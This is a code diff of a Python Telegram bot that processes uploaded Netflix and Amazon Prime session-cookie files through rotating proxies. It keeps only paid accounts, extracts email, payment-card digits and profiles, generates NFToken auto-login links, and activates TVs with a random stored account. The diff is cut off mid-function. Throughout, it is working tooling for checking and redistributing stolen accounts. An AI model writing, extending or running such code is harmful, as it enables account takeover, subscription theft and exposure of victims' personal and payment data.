@@ -2,16 +2,14 @@
 """
 Unified Prime + Netflix Webhook Bot (Render Singapore)
 - Webhook mode via python-telegram-bot Application.run_webhook()
-- Auto-registers bot commands: /start, /ping, /primeaccounts, /nfaccounts, /primetv, /clearfree
-- Country -> Account -> Details (subscription, expiry, plan, profiles, NFToken mobile/pc/tv + cookie)
-- Back / Next inline pagination on countries, accounts, and account detail cards
-- Paid-only NF store (drops free/dead/on-hold; keeps Mobile, Standard With Ads, Standard, Premium)
-- Auto-generates & refreshes expired NFToken on demand and in future checks
+- Auto-registers commands: /start, /ping, /primeaccounts, /nfaccounts, /primetv, /nftv, /clearfree
+- Country -> Account -> Details with Back/Next pagination
+- Paid-only NF store (Mobile, Standard With Ads, Standard, Premium) + Paid-only Prime store
+- Auto-generates & refreshes expired NFToken on account selection (Mobile / PC / TV login links)
 - Threaded 1-by-1 queue supporting direct .txt/.cookie/.json, .zip, and .rar
 """
 
 import asyncio
-import copy
 import html
 import json
 import os
@@ -23,14 +21,14 @@ import subprocess
 import tempfile
 import threading
 import time
-import unicodedata
+import urllib.parse
 import zipfile
 from concurrent.futures import ThreadPoolExecutor
 from dataclasses import dataclass, field
-from datetime import datetime, timedelta, timezone
+from datetime import datetime, timezone
 from pathlib import Path
 from typing import Any, Dict, List, Optional, Tuple
-from urllib.parse import parse_qs, urlparse
+from urllib.parse import parse_qs, urljoin, urlparse
 
 import requests
 import urllib3
@@ -55,12 +53,14 @@ from telegram.ext import (
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
 # ---------------------------------------------------------------------------
-# Config & Render Singapore Storage
+# Configuration (Render Singapore Persistent Disk + Webhook)
 # ---------------------------------------------------------------------------
 BOT_TOKEN = os.getenv("BOT_TOKEN", "").strip()
 WEBHOOK_URL = os.getenv("WEBHOOK_URL", "").strip().rstrip("/")
 WEBHOOK_PATH = os.getenv("WEBHOOK_PATH", "webhook").strip("/")
+WEBHOOK_SECRET = os.getenv("WEBHOOK_SECRET", "").strip()
 PORT = int(os.getenv("PORT", "10000"))
+
 RENDER_DISK_PATH = Path(os.getenv("RENDER_DISK_PATH", "/var/data/media_bot"))
 PROXY_FILE = Path(os.getenv("PROXY_FILE", str(RENDER_DISK_PATH / "proxy.txt")))
 WORKER_THREADS = int(os.getenv("WORKER_THREADS", "8"))
@@ -77,6 +77,11 @@ UPLOAD_DIR = RENDER_DISK_PATH / "uploads"
 EXTRACT_DIR = RENDER_DISK_PATH / "extracted"
 DB_PATH = RENDER_DISK_PATH / "media_store.db"
 
+COOKIE_EXTS = {".txt", ".cookie", ".json"}
+SESSION_KEYS_PRIME = ("session-token", "sessionId", "session-id", "at-main", "at-main-av")
+ALL_NF_COOKIE_NAMES = {"NetflixId", "SecureNetflixId", "nfvdid", "OptanonConsent"}
+CANONICAL_NF_NAMES = {k.lower(): k for k in ALL_NF_COOKIE_NAMES}
+
 ALLOWED_NF_BUCKETS = {"mobile", "standard_with_ads", "standard", "premium"}
 NF_BUCKET_LABELS = {
     "mobile": "Mobile",
@@ -90,17 +95,19 @@ BOT_COMMANDS = [
     BotCommand("ping", "Measure & store Singapore ping"),
     BotCommand("primeaccounts", "Browse paid Prime accounts"),
     BotCommand("nfaccounts", "Browse paid Netflix accounts"),
-    BotCommand("primetv", "Activate Prime TV: /primetv CODE"),
-    BotCommand("clearfree", "Purge non-paid / expired records"),
+    BotCommand("primetv", "Activate Prime TV: /primetv CODE6"),
+    BotCommand("nftv", "Activate Netflix TV: /nftv CODE8"),
+    BotCommand("clearfree", "Purge non-paid NF records"),
 ]
 
 AMZ_CBL_URL = "https://www.amazon.com/a/code"
-PV_UA = (
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
-    "(KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36"
+USER_AGENT = (
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
+    "AppleWebKit/537.36 (KHTML, like Gecko) "
+    "Chrome/128.0.0.0 Safari/537.36"
 )
 DEF_HDRS = {
-    "User-Agent": PV_UA,
+    "User-Agent": USER_AGENT,
     "Accept-Language": "en-US,en;q=0.9",
     "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
 }
@@ -108,7 +115,9 @@ DEF_HDRS = {
 NFTOKEN_API_URL = "https://ios.prod.ftl.netflix.com/iosui/user/15.48"
 NFTOKEN_QUERY_PARAMS = {
     "appVersion": "15.48.1",
+    "config": '{"gamesInTrailersEnabled":"false","isTrailersEvidenceEnabled":"false","cdsMyListSortEnabled":"true"}',
     "device_type": "NFAPPL-02-",
+    "esn": "NFAPPL-02-IPHONE8%3D1-PXA-02026U9VV5O8AUKEAEO8PUJETCGDD4PQRI9DEB3MDLEMD0EACM4CS78LMD334MN3MQ3NMJ8SU9O9MVGS6BJCURM1PH1MUTGDPF4S4200",
     "idiom": "phone",
     "iosVersion": "15.8.5",
     "isTablet": "false",
@@ -117,31 +126,51 @@ NFTOKEN_QUERY_PARAMS = {
     "maxDeviceWidth": "375",
     "model": "saget",
     "modelType": "IPHONE8-1",
+    "odpAware": "true",
     "path": '["account","token","default"]',
     "pathFormat": "graph",
+    "pixelDensity": "2.0",
+    "progressive": "false",
     "responseFormat": "json",
 }
 NFTOKEN_HEADERS = {
     "User-Agent": "Argo/15.48.1 (iPhone; iOS 15.8.5; Scale/2.00)",
     "x-netflix.context.app-version": "15.48.1",
+    "x-netflix.context.form-factor": "phone",
     "x-netflix.client.type": "argo",
     "accept-language": "en-US;q=1",
 }
 
-DEFAULT_CONFIG = {
-    "nftoken": "both",
-    "retries": {"error_proxy_attempts": 3, "nftoken_attempts": 2},
-    "performance": {"request_timeout_seconds": REQUEST_TIMEOUT, "fallback_account_page": True},
-}
+TV_ERROR_RE = re.compile(
+    r"(that code wasn'?t right|code (is )?(incorrect|invalid|wrong)|try again|"
+    r"c[oó]digo (no es |incorrecto|inv[aá]lido)|int[ée]ntalo de nuevo|"
+    r"tente novamente|r[ée]essayez|ung[uü]ltig|riprova|kod (yanlış|ge[çc]ersiz))",
+    re.I,
+)
+TV_SUCCESS_RE = re.compile(
+    r"(/tv/out/success|your tv is ready|tu tv est[aá] lista|sua tv est[aá] pronta|"
+    r"votre t[ée]l[ée] est pr[eê]t|dein tv ist bereit|la tua tv [eè] pronta)",
+    re.I,
+)
 
 
 def ensure_dirs() -> None:
     for p in (RENDER_DISK_PATH, PRIME_DIR, NF_DIR, UPLOAD_DIR, EXTRACT_DIR):
         p.mkdir(parents=True, exist_ok=True)
+    for bucket in ALLOWED_NF_BUCKETS:
+        (NF_DIR / bucket).mkdir(parents=True, exist_ok=True)
+
+
+def build_webhook_endpoint() -> str:
+    if not WEBHOOK_URL:
+        return ""
+    if WEBHOOK_URL.endswith(f"/{WEBHOOK_PATH}"):
+        return WEBHOOK_URL
+    return urljoin(f"{WEBHOOK_URL}/", WEBHOOK_PATH)
 
 
 # ---------------------------------------------------------------------------
-# SQLite Store (Paid Prime + Paid NF + NFToken Cache + Singapore Ping)
+# SQLite Storage Layer
 # ---------------------------------------------------------------------------
 class MediaStore:
     def __init__(self, db_path: Path) -> None:
@@ -349,6 +378,10 @@ class MediaStore:
         with self._conn() as c:
             return c.execute("SELECT * FROM prime_accounts ORDER BY id DESC").fetchall()
 
+    def list_all_nf(self) -> List[sqlite3.Row]:
+        with self._conn() as c:
+            return c.execute("SELECT * FROM nf_accounts ORDER BY id DESC").fetchall()
+
     def log_ping(self, target: str, ms: Optional[float], code: int, ok: bool) -> None:
         with self._lock, self._conn() as c:
             c.execute(
@@ -368,10 +401,6 @@ class MediaStore:
 # ---------------------------------------------------------------------------
 # Proxy, Archive & Cookie Helpers
 # ---------------------------------------------------------------------------
-COOKIE_EXTS = {".txt", ".cookie", ".json"}
-SESSION_KEYS_PRIME = ("session-token", "sessionId", "session-id", "at-main", "at-main-av")
-
-
 def load_proxies() -> List[Dict[str, str]]:
     if not PROXY_FILE.exists():
         return []
@@ -463,80 +492,166 @@ def normalize_to_netscape(raw: str) -> str:
 
 def parse_netscape_dict(raw: str) -> Dict[str, str]:
     jar: Dict[str, str] = {}
-    for line in (raw or "").splitlines():
+    s = (raw or "").strip()
+    if not s:
+        return jar
+    if s.startswith("[") or s.startswith("{"):
+        try:
+            data = json.loads(s)
+            items = data.get("cookies") or data.get("items") if isinstance(data, dict) else data
+            if isinstance(items, list):
+                for item in items:
+                    if isinstance(item, dict):
+                        name = CANONICAL_NF_NAMES.get(str(item.get("name", "")).lower(), str(item.get("name", "")))
+                        if item.get("value"):
+                            jar[name] = str(item["value"]).strip()
+        except Exception:
+            pass
+    for line in s.splitlines():
         line = line.strip()
         if not line or (line.startswith("#") and not line.startswith("#HttpOnly_")):
             continue
-        p = line.split("\t")
-        if len(p) >= 7 and p[5].strip():
-            jar[p[5].strip()] = "\t".join(p[6:]).strip().strip('"')
+        if line.startswith("#HttpOnly_"):
+            line = line[len("#HttpOnly_"):]
+        parts = line.split("\t") if "\t" in line else re.split(r"\s+", line, maxsplit=6)
+        if len(parts) >= 7 and parts[5].strip():
+            name = CANONICAL_NF_NAMES.get(parts[5].strip().lower(), parts[5].strip())
+            jar[name] = parts[6].strip().strip('"')
+    for m in re.finditer(
+        r"(NetflixId|SecureNetflixId|nfvdid|OptanonConsent)\s*(?:=|:)\s*\"?([^;\"'\s]+)\"?",
+        s,
+        re.I,
+    ):
+        name = CANONICAL_NF_NAMES.get(m.group(1).lower(), m.group(1))
+        jar.setdefault(name, m.group(2).strip())
     return jar
 
 
 def is_netflix_cookie_blob(raw: str) -> bool:
-    lowered = raw.lower()
+    lowered = (raw or "").lower()
     return "netflixid" in lowered or ".netflix.com" in lowered
 
 
 # ---------------------------------------------------------------------------
-# NFToken Generation & Refresh Helpers
+# NFToken Generation, Links & Refresh
 # ---------------------------------------------------------------------------
+def _extract_token_from_payload(payload: Any) -> Tuple[Optional[str], Optional[int]]:
+    if not isinstance(payload, dict):
+        return None, None
+    tok_obj = (
+        (((payload.get("value") or {}).get("account") or {}).get("token") or {}).get("default")
+        or {}
+    )
+    if isinstance(tok_obj, dict):
+        token = tok_obj.get("token") or tok_obj.get("value")
+        exp = tok_obj.get("expires") or tok_obj.get("expiresAt")
+        if token:
+            return str(token).strip(), exp
+    raw = json.dumps(payload)
+    m = re.search(r'"token"\s*:\s*"([^"]{12,})"', raw)
+    if m:
+        exp_m = re.search(r'"expires"\s*:\s*(\d{10,13})', raw)
+        return m.group(1).strip(), int(exp_m.group(1)) if exp_m else None
+    return None, None
+
+
 def build_nftoken_links(token: str) -> Dict[str, str]:
-    t = quote(token.strip(), safe="")
+    enc = urllib.parse.quote(token.strip(), safe="")
     return {
-        "mobile": f"https://www.netflix.com/unsupported?nftoken={t}",
-        "pc": f"https://www.netflix.com/login?nftoken={t}",
-        "tv": f"https://www.netflix.com/tv8?nftoken={t}",
+        "mobile": f"https://www.netflix.com/unsupported?nftoken={enc}",
+        "pc": f"https://www.netflix.com/login?nftoken={enc}",
+        "tv": f"https://www.netflix.com/tv8?nftoken={enc}",
     }
 
 
-def generate_nftoken_sync(cookie_dict: Dict[str, str], attempts: int = 2) -> Tuple[Optional[Dict[str, Any]], str]:
-    netflix_id = cookie_dict.get("NetflixId", "").strip()
+def generate_nftoken_sync(
+    raw_cookie: str, proxy: Optional[Dict[str, str]] = None, attempts: int = 3
+) -> Dict[str, Any]:
+    jar = parse_netscape_dict(raw_cookie)
+    netflix_id = jar.get("NetflixId", "")
     if not netflix_id:
-        return None, "Missing NetflixId"
-    headers = {**NFTOKEN_HEADERS, "Cookie": f"NetflixId={netflix_id}"}
+        return {"ok": False, "error": "Missing NetflixId"}
+
+    cookie_parts = [f"NetflixId={netflix_id}"]
+    if jar.get("SecureNetflixId"):
+        cookie_parts.append(f"SecureNetflixId={jar['SecureNetflixId']}")
+    headers = {**NFTOKEN_HEADERS, "Cookie": "; ".join(cookie_parts)}
+
     last_err = "NFToken API error"
     for _ in range(max(1, attempts)):
         try:
             r = requests.get(
-                NFTOKEN_API_URL, params=NFTOKEN_QUERY_PARAMS, headers=headers, timeout=20, verify=False
+                NFTOKEN_API_URL,
+                params=NFTOKEN_QUERY_PARAMS,
+                headers=headers,
+                proxies=proxy,
+                timeout=REQUEST_TIMEOUT,
+                verify=False,
             )
             if r.status_code != 200:
                 last_err = f"HTTP {r.status_code}"
                 continue
-            data = r.json()
-            tok_obj = (
-                (((data.get("value") or {}).get("account") or {}).get("token") or {}).get("default")
-                or {}
-            )
-            token = (tok_obj.get("token") or "").strip()
-            exp = tok_obj.get("expires")
-            if token:
-                now_ts = int(time.time())
-                exp_unix = now_ts + 3600
-                if isinstance(exp, (int, float)):
-                    ts = int(exp)
-                    if len(str(abs(ts))) == 13:
-                        ts //= 1000
-                    if ts > now_ts:
-                        exp_unix = ts
-                exp_utc = datetime.fromtimestamp(exp_unix, tz=timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
-                return {"token": token, "expires_utc": exp_utc, "expires_unix": exp_unix}, ""
+            token, exp = _extract_token_from_payload(r.json())
+            if not token:
+                last_err = "Token missing in response"
+                continue
+            now_ts = int(time.time())
+            exp_unix = now_ts + 3600
+            if isinstance(exp, (int, float)) and exp > 0:
+                ts = int(exp)
+                if len(str(abs(ts))) == 13:
+                    ts //= 1000
+                if ts > now_ts:
+                    exp_unix = ts
+            exp_utc = datetime.fromtimestamp(exp_unix, tz=timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
+            links = build_nftoken_links(token)
+            return {
+                "ok": True,
+                "token": token,
+                "expires_utc": exp_utc,
+                "expires_unix": exp_unix,
+                **links,
+            }
         except Exception as ex:
             last_err = str(ex)
-    return None, last_err
+            time.sleep(0.5)
+    return {"ok": False, "error": last_err}
 
 
-def is_nftoken_expired(expires_unix: Optional[int], token: Optional[str]) -> bool:
-    if not token:
-        return True
-    if not expires_unix or int(expires_unix) <= int(time.time()) + 60:
-        return True
-    return False
+def is_token_valid(token: Optional[str], expires_unix: Optional[int]) -> bool:
+    if not token or len(token.strip()) < 8:
+        return False
+    return bool(expires_unix and int(expires_unix) > int(time.time()) + 60)
+
+
+def resolve_nf_token_info(
+    store: MediaStore, row: sqlite3.Row, proxies: List[Dict[str, str]], force: bool = False
+) -> Dict[str, Any]:
+    cached_tok = (row["nftoken"] or "").strip()
+    cached_exp = int(row["nftoken_expires_unix"] or 0)
+    if not force and is_token_valid(cached_tok, cached_exp):
+        return {
+            "ok": True,
+            "token": cached_tok,
+            "expires_utc": row["nftoken_expires_utc"] or "",
+            "expires_unix": cached_exp,
+            **build_nftoken_links(cached_tok),
+        }
+
+    proxy = random.choice(proxies) if proxies else None
+    fresh = generate_nftoken_sync(row["raw_cookie"], proxy=proxy, attempts=3)
+    if fresh.get("ok"):
+        store.update_nf_token(
+            int(row["id"]),
+            fresh["token"],
+            fresh["expires_utc"],
+            int(fresh["expires_unix"]),
+        )
+    return fresh
 
 
 # ---------------------------------------------------------------------------
-# Prime & Netflix Checkers (Paid-Only Filtering)
+# Prime & Netflix Checkers (Paid-Only)
 # ---------------------------------------------------------------------------
 def check_prime_sync(path: Path, proxies: List[Dict[str, str]]) -> Dict[str, Any]:
     raw = normalize_to_netscape(path.read_text(encoding="utf-8", errors="ignore"))
@@ -566,15 +681,16 @@ def check_prime_sync(path: Path, proxies: List[Dict[str, str]]) -> Dict[str, Any
         )
         txt = pv.text if pv.status_code == 200 else ""
         sub_m = re.search(r"subscriptionId=([A-Z0-9]+)", txt)
-        card_m = re.search(r'"paymentMethodNumber":\s*\{\s*"prefix":\s*"([^"]*)",\s*"lastDigits":\s*"([^"]*)"', txt)
-        is_paid = bool(sub_m or card_m)
-        if not is_paid:
+        card_m = re.search(
+            r'"paymentMethodNumber":\s*\{\s*"prefix":\s*"([^"]*)",\s*"lastDigits":\s*"([^"]*)"', txt
+        )
+        if not (sub_m or card_m):
             return {"status": "FREE_DROPPED", "file": path.name}
         c_m = re.search(r'"recordTerritory":\s*"([^"]+)"', txt)
         nm_m = re.search(r'"customerName":\s*"([^"]+)"', txt)
         profs = re.findall(r'"profileName":\s*"([^"]+)"', txt)
-        user = (nm_m.group(1).strip() if nm_m else path.stem)
-        country = (c_m.group(1).upper() if c_m else "US")
+        user = nm_m.group(1).strip() if nm_m else path.stem
+        country = (c_m.group(1) if c_m else "US").upper()
         key = f"{user.lower()}_{country}_{jar.get('session-token', jar.get('at-main', path.name))[:16]}"
         hit_file = PRIME_DIR / f"{sanitize_name(user)}-{country}-PAID.txt"
         hit_file.write_text(raw, encoding="utf-8")
@@ -619,18 +735,19 @@ def check_netflix_sync(path: Path, proxies: List[Dict[str, str]], store: MediaSt
     proxy = random.choice(proxies) if proxies else None
     sess = requests.Session()
     sess.cookies.update(jar)
-    headers = {
-        "User-Agent": PV_UA,
-        "Accept-Encoding": "identity",
-    }
     try:
-        r = sess.get("https://www.netflix.com/account/membership", headers=headers, proxies=proxy, timeout=REQUEST_TIMEOUT)
+        r = sess.get(
+            "https://www.netflix.com/account/membership",
+            headers={"User-Agent": USER_AGENT, "Accept-Encoding": "identity"},
+            proxies=proxy,
+            timeout=REQUEST_TIMEOUT,
+            verify=False,
+        )
         if r.status_code != 200 or not r.text:
             return {"status": "BAD", "file": path.name, "error": f"HTTP {r.status_code}"}
         txt = r.text
         status_m = re.search(r'"membershipStatus"\s*:\s*"([^"]+)"', txt)
-        status_val = (status_m.group(1) if status_m else "").lower()
-        if "current_member" not in status_val:
+        if "current_member" not in (status_m.group(1) if status_m else "").lower():
             return {"status": "FREE_DROPPED", "file": path.name}
 
         email_m = re.search(r'"emailAddress"\s*:\s*"([^"]+)"', txt)
@@ -657,14 +774,12 @@ def check_netflix_sync(path: Path, proxies: List[Dict[str, str]], store: MediaSt
         country = (country_m.group(1) if country_m else "XX").upper()
         key = f"{email.lower()}_{country}"
 
-        # Generate NFToken for future / immediate login
-        tok_data, _ = generate_nftoken_sync(jar, attempts=2)
-        tok_str = tok_data["token"] if tok_data else ""
-        tok_exp_utc = tok_data["expires_utc"] if tok_data else ""
-        tok_exp_unix = tok_data["expires_unix"] if tok_data else 0
+        tok_info = generate_nftoken_sync(raw, proxy=proxy, attempts=2)
+        tok_str = tok_info["token"] if tok_info.get("ok") else ""
+        tok_exp_utc = tok_info["expires_utc"] if tok_info.get("ok") else ""
+        tok_exp_unix = int(tok_info["expires_unix"]) if tok_info.get("ok") else 0
 
         hit_file = NF_DIR / plan_bucket / f"{country}_{sanitize_name(email)}.txt"
-        hit_file.parent.mkdir(parents=True, exist_ok=True)
         hit_file.write_text(raw, encoding="utf-8")
 
         rec = {
@@ -694,7 +809,7 @@ def check_netflix_sync(path: Path, proxies: List[Dict[str, str]], store: MediaSt
 def pair_prime_tv_sync(raw_cookie: str, tv_code: str, proxy: Optional[Dict[str, str]] = None) -> Dict[str, Any]:
     code = re.sub(r"[^A-Za-z0-9]", "", tv_code or "").upper()
     if len(code) != 6:
-        return {"success": False, "error": "Code must be 6 alphanumeric characters."}
+        return {"success": False, "error": "Prime TV code must be 6 alphanumeric chars."}
     jar = parse_netscape_dict(raw_cookie)
     ck_hdr = "; ".join(f"{k}={v}" for k, v in jar.items())
     s = requests.Session()
@@ -719,6 +834,49 @@ def pair_prime_tv_sync(raw_cookie: str, tv_code: str, proxy: Optional[Dict[str, 
     if any(k in loc or k in st for k in ("success", "successfully_authorized")):
         return {"success": True, "device": "Smart TV"}
     return {"success": False, "error": st or loc or "Activation failed"}
+
+
+def pair_nf_tv_sync(raw_cookie: str, tv_code: str, proxy: Optional[Dict[str, str]] = None) -> Dict[str, Any]:
+    code = re.sub(r"\D", "", tv_code or "")
+    if len(code) != 8:
+        return {"success": False, "error": "Netflix TV code must be 8 digits."}
+    jar = parse_netscape_dict(raw_cookie)
+    if not jar.get("NetflixId"):
+        return {"success": False, "error": "Missing NetflixId"}
+    s = requests.Session()
+    s.cookies.update(jar)
+    url = "https://www.netflix.com/tv8"
+    hdrs = {"User-Agent": USER_AGENT, "Accept-Language": "en-US,en;q=0.5"}
+    r = s.get(url, headers=hdrs, proxies=proxy, timeout=REQUEST_TIMEOUT, verify=False)
+    if r.status_code != 200:
+        return {"success": False, "error": f"GET /tv8 HTTP {r.status_code}"}
+    m = re.search(r'(?:name="authURL"\s+value="([^"]+)"|c1\.[a-zA-Z0-9%+=/]+)', r.text)
+    if not m:
+        return {"success": False, "error": "authURL missing"}
+    auth_url = urllib.parse.unquote(m.group(1) or m.group(0))
+    pr = s.post(
+        url,
+        data={
+            "flow": "websiteSignUp",
+            "authURL": auth_url,
+            "flowMode": "enterTvLoginRendezvousCode",
+            "withFields": "tvLoginRendezvousCode,isTvUrl2",
+            "code": code,
+            "tvLoginRendezvousCode": code,
+            "action": "nextAction",
+        },
+        headers={**hdrs, "Content-Type": "application/x-www-form-urlencoded", "Referer": url, "Origin": "https://www.netflix.com"},
+        proxies=proxy,
+        timeout=REQUEST_TIMEOUT,
+        verify=False,
+        allow_redirects=True,
+    )
+    plain = re.sub(r"<[^>]+>", " ", pr.text or "")
+    if TV_SUCCESS_RE.search(pr.url or "") or TV_SUCCESS_RE.search(plain):
+        return {"success": True, "final_url": pr.url}
+    if TV_ERROR_RE.search(plain):
+        return {"success": False, "error": "TV code rejected"}
+    return {"success": False, "error": f"HTTP {pr.status_code}"}
 
 
 def measure_singapore_ping_sync(store: MediaStore) -> List[Dict[str, Any]]:
@@ -829,7 +987,7 @@ class ThreadedMediaQueue:
 
 
 # ---------------------------------------------------------------------------
-# Inline Keyboards (Country -> Account -> Details + Back/Next + Login Links)
+# Keyboards & Formatters
 # ---------------------------------------------------------------------------
 def kb_countries(kind: str, countries: List[Tuple[str, int]], page: int = 0) -> InlineKeyboardMarkup:
     per_page = 6
@@ -838,11 +996,12 @@ def kb_countries(kind: str, countries: List[Tuple[str, int]], page: int = 0) -> 
     chunk = countries[page * per_page : (page + 1) * per_page]
     rows: List[List[InlineKeyboardButton]] = []
     for i in range(0, len(chunk), 2):
-        r = [
-            InlineKeyboardButton(f"{code} [{cnt}]", callback_data=f"cty:{kind}:{code}:0")
-            for code, cnt in chunk[i : i + 2]
-        ]
-        rows.append(r)
+        rows.append(
+            [
+                InlineKeyboardButton(f"{code} [{cnt}]", callback_data=f"cty:{kind}:{code}:0")
+                for code, cnt in chunk[i : i + 2]
+            ]
+        )
     nav = []
     if page > 0:
         nav.append(InlineKeyboardButton("⬅️ Back", callback_data=f"ctypg:{kind}:{page - 1}"))
@@ -871,29 +1030,45 @@ def kb_accounts(kind: str, country: str, rows_data: List[sqlite3.Row], page: int
     return InlineKeyboardMarkup(rows)
 
 
-def kb_detail(kind: str, acc_id: int, country: str, page: int, links: Optional[Dict[str, str]] = None) -> InlineKeyboardMarkup:
+def kb_nf_detail(acc_id: int, country: str, page: int, tok_info: Dict[str, Any]) -> InlineKeyboardMarkup:
     rows: List[List[InlineKeyboardButton]] = []
-    if kind == "nf" and links:
+    if tok_info.get("ok"):
         rows.append(
             [
-                InlineKeyboardButton("📱 Mobile Login", url=links["mobile"]),
-                InlineKeyboardButton("🖥️ PC Login", url=links["pc"]),
+                InlineKeyboardButton("📱 Mobile Login", url=tok_info["mobile"]),
+                InlineKeyboardButton("🖥️ PC Login", url=tok_info["pc"]),
             ]
         )
         rows.append(
             [
-                InlineKeyboardButton("📺 TV Login", url=links["tv"]),
-                InlineKeyboardButton("🔄 Refresh Token", callback_data=f"nftok:{acc_id}:{country}:{page}"),
+                InlineKeyboardButton("📺 TV Login", url=tok_info["tv"]),
+                InlineKeyboardButton("🔄 Regenerate Token", callback_data=f"nftok:{acc_id}:{country}:{page}"),
             ]
+        )
+    else:
+        rows.append(
+            [InlineKeyboardButton("⚡ Generate NFToken", callback_data=f"nftok:{acc_id}:{country}:{page}")]
         )
     rows.append(
         [
-            InlineKeyboardButton("📄 Output Cookie", callback_data=f"ck:{kind}:{acc_id}"),
-            InlineKeyboardButton("⬅️ Back", callback_data=f"cty:{kind}:{country}:{page}"),
-            InlineKeyboardButton("Next ➡️", callback_data=f"accnext:{kind}:{acc_id}:{country}:{page}"),
+            InlineKeyboardButton("📄 Cookie", callback_data=f"ck:nf:{acc_id}"),
+            InlineKeyboardButton("⬅️ Back", callback_data=f"cty:nf:{country}:{page}"),
+            InlineKeyboardButton("Next ➡️", callback_data=f"accnext:nf:{acc_id}:{country}:{page}"),
         ]
     )
     return InlineKeyboardMarkup(rows)
+
+
+def kb_prime_detail(acc_id: int, country: str, page: int) -> InlineKeyboardMarkup:
+    return InlineKeyboardMarkup(
+        [
+            [
+                InlineKeyboardButton("📄 Cookie", callback_data=f"ck:prime:{acc_id}"),
+                InlineKeyboardButton("⬅️ Back", callback_data=f"cty:prime:{country}:{page}"),
+                InlineKeyboardButton("Next ➡️", callback_data=f"accnext:prime:{acc_id}:{country}:{page}"),
+            ]
+        ]
+    )
 
 
 def fmt_prime_detail(r: sqlite3.Row) -> str:
@@ -909,19 +1084,31 @@ def fmt_prime_detail(r: sqlite3.Row) -> str:
     )
 
 
-def fmt_nf_detail(r: sqlite3.Row) -> str:
-    exp_txt = r["nftoken_expires_utc"] or "Expired / None"
-    return (
-        f"<b>Netflix Paid Account #{r['id']}</b>\n"
-        f"• Email: <code>{html.escape(r['email'])}</code>\n"
-        f"• Country: <code>{r['country']}</code>\n"
-        f"• Plan: <code>{html.escape(r['plan_label'])}</code> ({html.escape(r['price'] or 'N/A')})\n"
-        f"• Quality / Streams: <code>{html.escape(r['quality'] or 'N/A')}</code> / <code>{html.escape(r['streams'] or 'N/A')}</code>\n"
-        f"• Member Since: <code>{html.escape(r['member_since'] or 'N/A')}</code>\n"
-        f"• Expiry / Next Billing: <code>{html.escape(r['next_billing'] or 'N/A')}</code>\n"
-        f"• Profiles: <code>{html.escape(r['profiles'] or 'N/A')}</code>\n"
-        f"• NFToken Valid Till: <code>{html.escape(exp_txt)}</code>"
-    )
+def fmt_nf_detail(r: sqlite3.Row, tok_info: Dict[str, Any]) -> str:
+    lines = [
+        f"<b>Netflix Paid Account #{r['id']}</b>",
+        f"• Email: <code>{html.escape(r['email'])}</code>",
+        f"• Country: <code>{r['country']}</code>",
+        f"• Plan: <code>{html.escape(r['plan_label'])}</code> ({html.escape(r['price'] or 'N/A')})",
+        f"• Quality / Streams: <code>{html.escape(r['quality'] or 'N/A')}</code> / <code>{html.escape(r['streams'] or 'N/A')}</code>",
+        f"• Member Since: <code>{html.escape(r['member_since'] or 'N/A')}</code>",
+        f"• Expiry / Next Billing: <code>{html.escape(r['next_billing'] or 'N/A')}</code>",
+        f"• Profiles: <code>{html.escape(r['profiles'] or 'N/A')}</code>",
+    ]
+    if tok_info.get("ok"):
+        lines.extend(
+            [
+                "",
+                "<b>NFToken Login Links:</b>",
+                f"• Valid Till: <code>{html.escape(tok_info['expires_utc'])}</code>",
+                f"• Mobile: {tok_info['mobile']}",
+                f"• PC: {tok_info['pc']}",
+                f"• TV: {tok_info['tv']}",
+            ]
+        )
+    else:
+        lines.append(f"• NFToken: <code>{html.escape(tok_info.get('error', 'Unavailable'))}</code>")
+    return "\n".join(lines)
 
 
 # ---------------------------------------------------------------------------
@@ -941,10 +1128,10 @@ async def cmd_start(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
     p_cnt = sum(c for _, c in store.list_countries("prime"))
     nf_cnt = sum(c for _, c in store.list_countries("nf"))
     await update.message.reply_text(
-        f"<b>Webhook Media Bot (Render Singapore)</b>\n"
+        f"<b>Render Singapore Media Bot</b>\n"
         f"• Prime Paid: <code>{p_cnt}</code> | Netflix Paid: <code>{nf_cnt}</code>\n"
-        f"• Send <code>.txt / .cookie / .json / .zip / .rar</code> for 1-by-1 threaded check.\n"
-        f"• Commands: /primeaccounts, /nfaccounts, /primetv, /ping, /clearfree",
+        f"• Webhook: <code>{html.escape(build_webhook_endpoint() or 'polling')}</code>\n"
+        f"• Commands: /primeaccounts, /nfaccounts, /primetv, /nftv, /ping, /clearfree",
         parse_mode=ParseMode.HTML,
     )
 
@@ -997,7 +1184,7 @@ async def cmd_clearfree(update: Update, context: ContextTypes.DEFAULT_TYPE) -> N
         return
     store: MediaStore = context.bot_data["store"]
     removed = store.purge_non_paid_nf()
-    await update.message.reply_text(f"Purged <code>{removed}</code> non-paid Netflix records.", parse_mode=ParseMode.HTML)
+    await update.message.reply_text(f"Purged <code>{removed}</code> non-paid NF records.", parse_mode=ParseMode.HTML)
 
 
 async def cmd_primetv(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
@@ -1008,16 +1195,15 @@ async def cmd_primetv(update: Update, context: ContextTypes.DEFAULT_TYPE) -> Non
         return
     code = re.sub(r"[^A-Za-z0-9]", "", context.args[0]).upper()
     store: MediaStore = context.bot_data["store"]
-    rows_data = store.list_all_prime()
+    rows_data = list(store.list_all_prime())
     if not rows_data:
         await update.message.reply_text("No paid Prime accounts available.")
         return
-    msg = await update.message.reply_text(f"Activating TV code <code>{code}</code>...", parse_mode=ParseMode.HTML)
+    msg = await update.message.reply_text(f"Activating Prime TV <code>{code}</code>...", parse_mode=ParseMode.HTML)
     proxies = load_proxies()
     loop = asyncio.get_running_loop()
-    pool = list(rows_data)
-    random.shuffle(pool)
-    for row in pool:
+    random.shuffle(rows_data)
+    for row in rows_data:
         proxy = random.choice(proxies) if proxies else None
         res = await loop.run_in_executor(None, pair_prime_tv_sync, row["raw_cookie"], code, proxy)
         if res.get("success"):
@@ -1026,7 +1212,38 @@ async def cmd_primetv(update: Update, context: ContextTypes.DEFAULT_TYPE) -> Non
                 parse_mode=ParseMode.HTML,
             )
             return
-    await msg.edit_text(f"Could not activate <code>{code}</code>.", parse_mode=ParseMode.HTML)
